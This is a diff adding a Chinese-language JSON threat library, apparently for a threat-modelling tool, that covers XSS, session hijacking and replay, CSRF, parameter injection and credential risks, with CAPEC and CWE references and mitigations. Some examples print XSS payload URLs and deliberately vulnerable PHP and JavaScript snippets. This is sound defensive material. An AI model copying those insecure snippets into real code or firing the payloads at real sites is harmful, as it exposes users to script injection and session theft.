+    "details": "此类攻击属于跨站脚本（XSS）的一种形式，攻击者将恶意脚本注入由浏览器解析的客户端 HTML 内容中。脆弱的 Web 应用在返回页面时包含用于操作 DOM 的客户端脚本，这些脚本未对输入进行有效验证，或未对输出进行安全编码，导致攻击者能够注入恶意脚本并触发 XSS。与传统 XSS 不同的是，传统 XSS 在页面加载时立即执行恶意脚本，而 DOM-Based XSS 则通常在页面加载后某个时间点才被触发。更关键的是，在某些 DOM-Based XSS 场景中，恶意脚本完全不会发送到服务器，从而能够绕过所有服务器端过滤机制。",
+    "Likelihood Of Attack": "High",
+    "severity": "Very High",
+    "condition": "target.allowsClientSideScripting is True and (target.controls.sanitizesInput is False or target.controls.validatesInput is False)",
+    "prerequisites": "应用基于启用脚本的浏览器执行。应用使用客户端脚本操作 DOM。应用未对不可信输入进行严格的验证或输出编码。",
+    "mitigations": "使用不允许客户端脚本的浏览器技术。对所有由客户端脚本输出到 DOM 的内容进行适当字符编码。确保所有用户输入在使用前均经过严格验证。",
+    "example": "某 Web 应用通过查询参数 mode 控制页面表单字段的启用/禁用，并使用 JavaScript 将 URL 中的 mode 值动态写入页面：<script>document.write('<p>Mode is: ' + document.location.href.substring(document.location.href.indexOf('mode=') + 5) + '</p>');</script>。由于未进行任何输入验证或输出编码，攻击者可构造恶意链接，例如：http://my.site.com/aform.html?mode=<script>alert('hi');</script>，受害者点击后会执行恶意脚本。此外，攻击者也可通过 URL Fragment（#）注入恶意代码，如：http://my.site.com/aform.html#mode=<script>alert('hi')</script>，由于 fragment 不会发送到服务器，因此可绕过所有服务器端过滤，但浏览器仍会执行该脚本。",
+    "references": "https://capec.mitre.org/data/definitions/588.html"
+  },
+  {
+    "SID": "AC16",
+    "target": ["Server"],
+    "description": "通过预测会话凭证进行伪造（Session Credential Falsification through Prediction）",
+    "details": "该攻击针对可预测的会话 ID，通过猜测或推断会话标识符来获得未授权访问。若目标系统生成的 Session ID 基于可预测信息（例如时间、进程 ID、IP 地址等），攻击者即可使用会话劫持、会话伪造等方式冒充合法用户或提升权限。",
+    "Likelihood Of Attack": "High",
+    "severity": "High",
+    "condition": "target.controls.usesStrongSessionIdentifiers is False",
+    "prerequisites": "目标主机使用 Session ID 跟踪用户会话。Session ID 用于控制资源访问。Session ID 基于可预测信息生成，例如时间、IP、PID 等。",
+    "mitigations": "使用强随机数生成器创建 Session ID。使用足够长度的 Session ID。切勿使用基于用户可见信息（如时间）生成会话标识符。可参考 RFC1750 采用高熵随机数生成方法。若 Session ID 暴露给用户（例如存放于 Cookie 中），应对其进行加密。",
+    "example": "Jetty 在多个版本中使用 java.util.random 生成 Session ID，导致攻击者可通过暴力破解或预测方式获取有效 Session ID，并进行会话劫持（CVE-2006-6969）。Apache mod_usertrack 模块使用主机 IP、系统时间和进程 ID 生成 Session ID，导致本地用户可预测其它用户会话，从而绕过认证（CVE-2001-1534）。",
+    "references": "https://capec.mitre.org/data/definitions/59.html"
+  },
+  {
+    "SID": "INP39",
+    "target": ["Process"],
+    "description": "反射型 XSS（Reflected XSS）",
+    "details": "反射型 XSS 是一种恶意脚本从脆弱 Web 应用“反射”到受害者浏览器中执行的攻击方式。攻击者先将恶意脚本通过 URL、邮件、钓鱼链接等方式传递给受害者，并诱导其访问。受害者请求到达脆弱服务器后，服务器直接将恶意输入内容写入响应中并返回给受害者，从而执行恶意脚本。反射型 XSS 常利用未预期承载脚本的元素，例如 <img>，或通过 onload、onmouseover 等事件属性注入恶意代码，以绕过常规过滤。",
+    "Likelihood Of Attack": "High",
+    "severity": "Very High",
+    "condition": "target.allowsClientSideScripting is True and (target.controls.sanitizesInput is False or target.controls.validatesInput is False)",
+    "prerequisites": "应用基于启用脚本的浏览器执行。应用未对不可信输入进行严格验证或输出编码。",
+    "mitigations": "使用禁用客户端脚本的浏览器技术。严格执行类型、字符和编码验证。确保所有用户输入在使用前均经过严格验证和处理。",
+    "example": "某 Web 应用通过 URL 参数 mode 生成 HTML 输出，并直接使用：<?php echo 'Mode is: ' . $_GET['mode'];?>。未进行任何验证即可被攻击者构造恶意链接：http://my.site.com/aform.html?mode=<script>alert('hi');</script>。另一示例中，应用将 HTTP_REFERER 直接写入页面链接中：<?php echo \"<a href='$_SERVER[HTTP_REFERER]'>Test URL</a>\";?>。攻击者可通过恶意页面构造带恶意 Referer 的请求，使受害者浏览器执行其中的脚本。",
+    "references": "https://capec.mitre.org/data/definitions/591.html"
+  },
+  {
+    "SID": "INP40",
+    "target": ["Process"],
+    "description": "存储型 XSS（Stored XSS）",
+    "details": "存储型 XSS 是恶意脚本被永久存储在脆弱 Web 应用的数据存储中，并在后续响应中被返回给受害者浏览器执行的一类攻击。攻击者将恶意脚本作为输入提交，服务器错误地将其视为合法数据并存储下来。当受害者访问包含恶意脚本的内容时，该脚本将在受害者浏览器中执行。该类 XSS 常出现在论坛留言、用户资料、日志系统等存储用户输入的功能中。攻击者常利用不被预期承载脚本的元素，如 <img> 标签或事件属性 onload/onmouseover，以绕过过滤机制。",
+    "Likelihood Of Attack": "High",
+    "severity": "Very High",
+    "condition": "target.allowsClientSideScripting is True and (target.controls.sanitizesInput is False or target.controls.validatesInput is False)",
+    "prerequisites": "应用依赖启用脚本的浏览器运行。应用未对不可信输入进行严格过滤或编码。应用会将用户输入存储到数据库或日志等存储系统中。",
+    "mitigations": "使用禁用客户端脚本的浏览器技术。使用严格的类型、字符和编码验证策略。确保所有用户输入在存储前经过严格验证和清洗。",
+    "example": "攻击者向系统提交新用户记录，并在用户名字段中注入恶意脚本。系统未验证该字段，导致管理控制台日志中包含恶意脚本。当管理员查看日志时，浏览器执行脚本并泄露其认证 Cookie，从而被攻击者盗用。另一例子中，论坛允许 HTML 内容，攻击者在 <img> 标签中嵌入 JavaScript，诱导受害者浏览帖子时执行恶意脚本。",
+    "references": "https://capec.mitre.org/data/definitions/592.html"
+  },
+  {
+    "SID": "AC17",
+    "target": ["Server"],
+    "description": "会话劫持（服务器端）（Session Hijacking - ServerSide）",
+    "details": "该攻击利用应用在使用会话执行认证时的弱点，攻击者通过窃取或操控有效会话，获得未授权访问。会话标识（Session ID）若在传输过程中暴露、未加密、或可预测，攻击者即可利用相关漏洞冒充合法用户。",
+    "Likelihood Of Attack": "High",
+    "severity": "Very High",
+    "prerequisites": "应用依赖会话执行身份认证。",
+    "condition": "target.controls.usesStrongSessionIdentifiers is False",
+    "mitigations": "正确加密和签名会话令牌，采用高熵安全机制生成会话密钥。启用会话超时机制，在用户长时间未操作时自动失效，并在用户重新登录时重新创建新的会话标识。",
+    "example": "跨站脚本攻击（XSS）常被用于执行会话劫持。攻击者通过注入 JavaScript 窃取受害者的 Session ID，例如构造恶意链接诱使受害者点击后执行窃取脚本，攻击者即可使用被盗 Session ID 登录系统。",
+    "references": "https://capec.mitre.org/data/definitions/593.html"
+  },
+  {
+    "SID": "AC18",
+    "target": [
+      "Process"
+    ],
+    "description": "会话劫持 - 客户端侧",
+    "details": "此类攻击利用应用在会话认证机制上的弱点，攻击者能够窃取或操控一个有效的会话，从而在客户端侧获得未授权访问。攻击的核心是会话标识符（Session ID）在传输或存储过程中缺乏安全保护，使得攻击者可以获取或篡改该会话标识并冒充受害者。",
+    "Likelihood Of Attack": "High",
+    "severity": "Very High",
+    "prerequisites": "应用依赖会话机制完成认证。",
+    "condition": "(target.controls.usesStrongSessionIdentifiers is False or target.controls.encryptsCookies is False) and target.controls.definesConnectionTimeout is False",
+    "mitigations": "确保身份令牌在传输过程中被正确加密和签名，并使用具备高熵的行业标准机制生成会话密钥。大多数标准 Web / 应用服务器已内置此类机制。为所有会话配置超时策略，当用户未主动注销时，应在一段不活跃时间后自动失效。如用户重新登录，应重新生成新的会话密钥。",
+    "example": "跨站脚本注入（XSS）是典型的会话劫持方式。攻击者可通过注入 JavaScript 代码窃取受害者的 Session ID。当受害者点击带恶意 JavaScript 的精心构造链接后，该脚本会在受害者浏览器中执行并将 Session ID 泄露给攻击者。",
+    "references": "https://capec.mitre.org/data/definitions/593.html"
+  },
+  {
+    "SID": "INP41",
+    "target": [
+      "Process"
+    ],
+    "description": "参数注入",
+    "details": "攻击者通过向目标暴露的服务或方法传递未验证、未过滤的参数，注入恶意数据或命令语法，从而改变应用程序的状态或行为。这类攻击常发生在应用直接将用户输入拼接到命令行或脚本执行环境中时，导致命令被恶意操控。",
+    "Likelihood Of Attack": "High",
+    "severity": "High",
+    "condition": "target.controls.validatesInput is False or target.controls.sanitizesInput is False",
+    "prerequisites": "目标软件未能对用户输入进行必要的过滤或清理，导致恶意内容能够触发 shell 的异常行为。软件允许未验证的输入被传递至 OS shell 执行，并且（可选）系统允许将执行结果返回给客户端。",
+    "mitigations": "设计层面：禁止将用户输入直接与命令行指令拼接，默认将所有输入视为不可信，并通过专门函数对输入进行类型转换与安全过滤。设计层面：限制程序权限，即使元字符或其他方式绕过输入校验并取得 shell，也无法在高权限下运行。可使用 chroot 监狱实现隔离。实现层面：实现审计日志，并将日志写入独立主机，以便在发生入侵时保留证据和事件细节。",
+    "example": "Java Web Start 技术曾发生参数注入漏洞。JNLP 文件描述程序的属性，如果攻击者在合法属性后追加恶意命令，这些命令被传递到客户端命令行中执行，从而导致执行环境被利用。[R.6.2]",
+    "references": "https://capec.mitre.org/data/definitions/6.html"
+  },
+  {
+    "SID": "AC19",
+    "target": [
+      "Server"
+    ],
+    "description": "会话 ID 重放（Session Replay）- 服务端侧",
+    "details": "该攻击针对有效会话 ID 的重用，通过冒充合法用户来获得权限。攻击者尝试重复使用此前交易中窃取的 Session ID，从而执行伪装或会话劫持攻击。这类攻击通常被称为“会话重放”。",
+    "Likelihood Of Attack": "High",
+    "severity": "High",
+    "condition": "target.usesSessionTokens is True and target.controls.implementsNonce is False",
+    "prerequisites": "目标系统使用会话 ID 跟踪用户。会话 ID 用于控制访问资源。目标系统使用的 Session ID 未得到充分保护，容易被窃取。",
+    "mitigations": "用户登出后必须立即使 Session ID 失效。为所有 Session ID 设置超时策略。保护客户端与服务器之间的通信（例如使用 SSL）以缓解中间人攻击。避免通过 GET 方法传递 Session ID，否则会暴露在 URL 中并可能被日志记录。始终避免在 URL 中包含会话 ID。对会话数据进行加密。使用多因素认证。",
+    "example": "OpenSSL 和 SSLeay 存在允许攻击者重用 SSL 会话从而绕过访问控制的漏洞（CVE-1999-0428）。Merak Mail IceWarp Web Mail 使用静态会话标识符，且跨会话不变化，使远程攻击者能够获取会话 ID 并冒充用户（CVE-2002-0258）。",
+    "references": "https://capec.mitre.org/data/definitions/60.html"
+  },
+  {
+    "SID": "AC20",
+    "target": [
+      "Process"
+    ],
+    "description": "会话 ID 重放（Session Replay）- 客户端侧",
+    "details": "该攻击通过重用有效的会话 ID 来冒充合法用户，以获取未授权访问。攻击者重放此前交易中窃取的 Session ID，从而发起伪装与会话劫持攻击。这类攻击同称为“会话重放攻击”。",
+    "Likelihood Of Attack": "High",
+    "severity": "High",
+    "condition": "target.controls.definesConnectionTimeout is False and (target.controls.usesMFA is False or target.controls.encryptsSessionData is False)",
+    "prerequisites": "目标系统使用会话 ID 追踪用户。会话 ID 控制资源访问。会话 ID 未得到适当保护，容易被盗取。",
+    "mitigations": "用户注销后必须立即使 Session ID 失效。为所有 Session ID 配置超时策略。保护客户端与服务器的通信（例如使用 SSL）以防中间人攻击。避免通过 GET 方法传递 Session ID，并避免在 URL 中写入会话标识（URL 常被记录至日志）。对与 Session ID 关联的数据进行加密。使用多因素认证增强安全性。",
+    "example": "OpenSSL 和 SSLeay 允许远程攻击者重用 SSL 会话并绕过访问控制（CVE-1999-0428）。Merak Mail IceWarp Web Mail 使用静态会话标识符，使得攻击者可通过截获 ID 来冒充用户（CVE-2002-0258）。",
+    "references": "https://capec.mitre.org/data/definitions/60.html"
+  },
+  {
+    "SID": "AC21",
+    "target": [
+      "Process"
+    ],
+    "description": "跨站请求伪造（CSRF）",
+    "details": "攻击者构造并传播恶意链接（例如通过网页、电子邮件等），诱导用户点击并对第三方应用执行恶意操作。如果成功，目标应用会以用户的权限处理并接受该请求。这类攻击利用了 Web 应用对用户 Session Cookie 的持久性与隐式信任。一旦用户完成认证并且会话 Cookie 被创建，后续所有请求（包括攻击者诱导的恶意请求）都会因携带合法 Cookie 而被自动认证。",
+    "Likelihood Of Attack": "High",
+    "severity": "Very High",
+    "prerequisites": "",
+    "condition": "target.controls.implementsCSRFToken is False or target.controls.verifySessionIdentifiers is False",
+    "mitigations": "使用加密的 CSRF Token 将请求与具体操作绑定，可在每次请求时重新生成 Token，一旦 Token 与期望操作不符则拒绝请求。可选地依据 HTTP Referrer 判断请求来源的合法性（但不可靠）。对于涉及敏感操作的请求，可要求用户进行确认，或触发二次认证。在所有情况下，每个请求都必须验证其认证 Token 并检查当前会话上下文中的授权状态。",
+    "example": "当用户登录银行账户后，攻击者向其发送包含诱饵内容的邮件，引导受害者点击恶意链接。该链接可能包含隐藏的脚本（例如通过 iFrame），模拟合法表单提交，如转账操作。由于受害者浏览器携带合法 Session Cookie，目标应用会错误地接受并执行恶意请求。在 @Mail WebMail 4.51 中，util.pl 的 CSRF 漏洞允许远程攻击者在未授权的情况下修改设置或执行敏感操作。",
+    "references": "https://capec.mitre.org/data/definitions/62.html"
+  },
+  {
+    "SID": "DS06",
+    "target": [
+      "Dataflow"
+    ],
+    "description": "数据泄露",
+    "details": "攻击者能够访问未被充分保护的传输中或静态存储的数据。如果攻击者能够解密某个已存储的密码，则可能利用该密码进一步访问其他服务，导致更大范围的安全破坏。",
+    "Likelihood Of Attack": "High",
+    "severity": "Very High",
+    "prerequisites": "",
+    "condition": "target.hasDataLeaks()",
+    "mitigations": "所有数据在传输过程中都必须加密。所有个人身份信息（PII）及受限数据必须在静态存储时加密。如果服务需要存储用于用户认证或连接认证的凭据，应仅存储使用密码学算法生成的哈希，以便在验证时仅执行比较而无需恢复明文。若客户端需要在本地文件或数据存储中保存凭据，则必须尽可能严格限制访问权限，例如使用合理的文件权限、权限受限的数据库用户或独立的存储机制。",
+    "example": "某应用与数据库连接时未启用 TLS，在数据库查询中直接将用户输入的密码与存储的哈希值进行比较，而不是取回哈希后在本地比较，从而导致传输过程存在数据泄露风险。",
+    "references": "https://cwe.mitre.org/data/definitions/311.html, https://cwe.mitre.org/data/definitions/312.html, https://cwe.mitre.org/data/definitions/916.html, https://cwe.mitre.org/data/definitions/653.html"
+  },
+  {
+    "SID": "DR01",
+    "target": [
+      "Dataflow"
+    ],
+    "description": "敏感数据未受保护",
+    "details": "攻击者能够访问未被充分保护的传输中或静态存储的数据。如果攻击者能够解密某个已存储的密码，则可能利用该密码进一步访问其他服务。",
+    "Likelihood Of Attack": "Low",
+    "severity": "High",
+    "prerequisites": "",
+    "condition": "(target.hasDataLeaks() or any(d.isCredentials or d.isPII for d in target.data)) and (not target.controls.isEncrypted or (not target.isResponse and any(d.isStored and d.isDestEncryptedAtRest for d in target.data)) or (target.isResponse and any(d.isStored and d.isSourceEncryptedAtRest for d in target.data)))",
+    "mitigations": "所有数据在传输中必须加密。所有 PII 与受限数据在静态存储时必须加密。如果服务需要存储凭据，应仅存储密码学安全哈希，以避免必须恢复明文。如果客户端需要在文件或数据仓库存储凭据，应最大限度限制访问权限，如使用严格的文件权限、权限受限的数据库账户或独立存储。",
+    "example": "",
+    "references": "https://cwe.mitre.org/data/definitions/311.html, https://cwe.mitre.org/data/definitions/312.html, https://cwe.mitre.org/data/definitions/916.html, https://cwe.mitre.org/data/definitions/653.html"
+  },
+  {
+    "SID": "AC22",
+    "DEPRECATED": "AC22 was replaced by AC23 and AC24. Forcing short lived credentials by rotating the credentials regularly is no longer recommended. It better to go for long living strong credentials, which can be easily replaced, when a disclosure has happend.",
+    "target": [
+      "Dataflow"
+    ],
+    "description": "凭据老化",
+    "details": "如果系统未对凭据（密码或证书）生命周期进行管理，用户将缺乏及时更新密码或轮换证书的动力。密码长期不更新或证书长期有效均可能削弱凭据整体安全性，增加被破解与滥用的风险。",
+    "Likelihood Of Attack": "Medium",
+    "severity": "High",
+    "prerequisites": "",
+    "condition": "any(d.isCredentials for d in target.data) and target.sink.inScope and any(d.credentialsLife in (Lifetime.UNKNOWN, Lifetime.LONG, Lifetime.MANUAL, Lifetime.HARDCODED) for d in target.data)",
+    "mitigations": "所有密码和其他凭据应设定相对较短的有效期，并在特殊情况下可立即吊销。",
+    "example": "",
+    "references": "https://cwe.mitre.org/data/definitions/262.html, https://cwe.mitre.org/data/definitions/263.html, https://cwe.mitre.org/data/definitions/798.html"
+  },
+  {
+    "SID": "AC23",
+    "target": [
+      "Dataflow"
+    ],
+    "description": "凭据泄露",
+    "details": "如果凭据（密码或证书）具有较长的生命周期，且无法被快速吊销或轮换，那么一旦泄露其影响将十分严重。",
+    "Likelihood Of Attack": "Medium",
+    "severity": "High",
+    "prerequisites": "",
+    "condition": "any(d.isCredentials for d in target.data) and target.sink.inScope and any(d.credentialsLife in (Lifetime.UNKNOWN, Lifetime.LONG, Lifetime.MANUAL) for d in target.data)",
+    "mitigations": "长期有效的凭据必须具有足够的熵和长度以适应未来威胁，尤其是在凭据使用期限未知的情况下。此外，应具备在发现泄露迹象时立即吊销凭据的能力。应监控凭据的使用情况，以便及时发现异常或可疑行为。",
+    "example": "",
+    "references": "https://pages.nist.gov/800-63-3/sp800-63b.html#sec6"
+  },
+  {
+    "SID": "AC24",
+    "target": [
+      "Dataflow"
+    ],
+    "description": "使用硬编码凭据",
+    "details": "硬编码的凭据（密码或证书）无法被更改，一旦泄露，攻击者即可绕过认证机制直接访问系统。",
+    "Likelihood Of Attack": "High",
+    "severity": "Very High",
+    "prerequisites": "",
+    "condition": "any(d.isCredentials for d in target.data) and target.sink.inScope and any(d.credentialsLife == Lifetime.HARDCODED for d in target.data)",
+    "mitigations": "应避免使用硬编码凭据。如果不得不使用，必须确保能够更改或禁用这些凭据。典型方法包括“首次登录”模式，要求用户在首次使用时强制修改凭据。如果凭据无法修改，生产环境中唯一可行的防御措施是停用或移除受影响的组件。",
+    "example": "",
+    "references": "https://cwe.mitre.org/data/definitions/798.html, https://cwe.mitre.org/data/definitions/259.html, https://cwe.mitre.org/data/definitions/321.html"
+  }
+]
+
+
